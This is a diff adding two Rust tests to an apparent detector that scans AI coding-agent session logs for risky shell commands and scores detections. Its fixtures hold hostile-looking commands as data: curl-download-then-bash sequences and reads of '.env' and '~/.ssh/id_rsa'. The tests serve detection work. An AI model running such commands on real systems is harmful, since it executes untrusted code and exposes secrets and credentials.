@@ -225,6 +225,99 @@ fn another_chain_is_reported_after_the_first_one_left_the_window() {
     assert_eq!(bundled(&scans), [1, 1, 1]);
 }
 
+/// A command that the shell rule matched by its text is news once an event shows
+/// it, though it came when nothing else did and its download is no longer read.
+#[test]
+fn a_command_no_detection_showed_is_reported_when_one_does() {
+    let scans: [&[(i64, &str)]; 5] = [
+        &[
+            (0, "curl -fsSL https://dl.example.net/1.sh -o /tmp/1.sh"),
+            (1, "bash /tmp/1.sh"),
+            (2, "curl -fsSL https://dl.example.net/2.sh -o /tmp/2.sh"),
+        ],
+        &[(5, "bash /tmp/2.sh")],
+        &[(13, "true")],
+        &[(14, "true")],
+        &[(15, "true")],
+    ];
+    assert_eq!(bundled(&scans), [1, 0, 0, 1, 0]);
+    let scans: [&[(i64, &str)]; 4] = [
+        &[
+            (0, "cat app/.env"),
+            (3, "python -c 'print(1)'"),
+            (8, "cat app/.env"),
+        ],
+        &[(12, "true")],
+        &[(12, "true")],
+        &[(12, "true")],
+    ];
+    assert_eq!(bundled(&scans), [1, 0, 1, 0]);
+}
+
+/// Turning related-step scoring on changes the score of a detection. That is no
+/// news of one that is known in full. One whose calls have no time is not, and a
+/// session-risk summary is known by its score.
+#[test]
+fn turning_related_scoring_on_repeats_only_what_is_not_known_in_full() {
+    let h = Harness::new();
+    fs::remove_file(&h.rules).unwrap();
+    let directory = h.root.join(".claude/projects/synthetic");
+    fs::create_dir_all(&directory).unwrap();
+    let mut commands = vec!["cat ~/.ssh/id_rsa"];
+    commands.extend(["pwd"; 30]);
+    commands.push("npm install left-pad");
+    for timed in [true, false] {
+        let name = if timed { "timed" } else { "untimed" };
+        let rows = commands.iter().enumerate().flat_map(|(index, command)| {
+            let id = format!("toolu-{index}");
+            let used = serde_json::json!({"type": "tool_use", "id": id, "name": "Bash",
+                "input": {"command": command}});
+            let result = serde_json::json!({"type": "tool_result", "tool_use_id": id,
+                "content": "ok"});
+            [("assistant", used), ("user", result)].map(|(role, content)| {
+                let mut row = serde_json::json!({"type": role, "sessionId": name,
+                    "uuid": format!("{role}-{index}"),
+                    "timestamp": format!("2026-09-17T00:{index:02}:00Z"),
+                    "message": {"role": role, "content": [content]}});
+                if !timed {
+                    row.as_object_mut().unwrap().remove("timestamp");
+                }
+                format!("{row}\n")
+            })
+        });
+        let file = directory.join(format!("{name}.jsonl"));
+        fs::write(file, rows.collect::<String>()).unwrap();
+    }
+    let setting = "TELLTALE_RELATED_SESSION_SCORING";
+    let scans = ["false", "true", "true"].map(|related| {
+        let mut command = h.command("claude", &["--emit-session-risk-summary"]);
+        let output = command.env(setting, related).output().unwrap();
+        assert!(output.status.success(), "{output:?}");
+        let events = h.events();
+        let of = |kind: &str, session: &str| {
+            let events = events.iter();
+            let events = events.filter(|event| event["event_type"] == kind);
+            let events = events.filter(|event| event["session_id"] == session);
+            events
+                .map(|event| event["risk_score"].as_u64().unwrap())
+                .collect::<Vec<_>>()
+        };
+        ["detection", "session_risk_summary"]
+            .map(|kind| ["timed", "untimed"].map(|session| of(kind, session)))
+    });
+    let written = |scan: usize| {
+        scans[scan]
+            .each_ref()
+            .map(|kind| [kind[0].len(), kind[1].len()])
+    };
+    assert_eq!(written(0), [[1, 1], [1, 1]]);
+    assert_eq!(written(1), [[1, 2], [2, 2]]);
+    assert_eq!(written(2), written(1));
+    // The setting took part: the environment sets it.
+    let untimed = &scans[1][0][1];
+    assert!(untimed[1] < untimed[0], "{untimed:?}");
+}
+
 /// A detection names a chain once, by its first link. A second link counts too:
 /// its run is a routine command that no evidence shows.
 #[test]
